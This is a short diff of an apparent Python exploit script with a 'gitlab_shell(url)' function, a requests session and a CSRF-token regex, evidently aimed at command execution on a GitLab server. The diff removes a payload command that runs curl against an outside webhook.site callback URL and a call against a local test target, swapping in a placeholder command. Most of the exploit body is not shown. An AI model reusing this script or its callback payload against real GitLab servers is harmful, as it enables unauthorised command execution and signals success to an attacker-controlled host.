@@ -4,7 +4,8 @@ import requests
 
 
 
-command = 'curl https://webhook.site/e5ba363a-bda5-461d-ba24-514a86029a42/gitlab'
+command = 'cmd  aqui'
+
 session = requests.session()
 CSRF_PATTERN = re.compile(rb'csrf-token" content="(.*?)" />')
 
@@ -32,4 +33,4 @@ def gitlab_shell(url):
 
 
 
-gitlab_shell('http://127.0.0.1:8080')
+
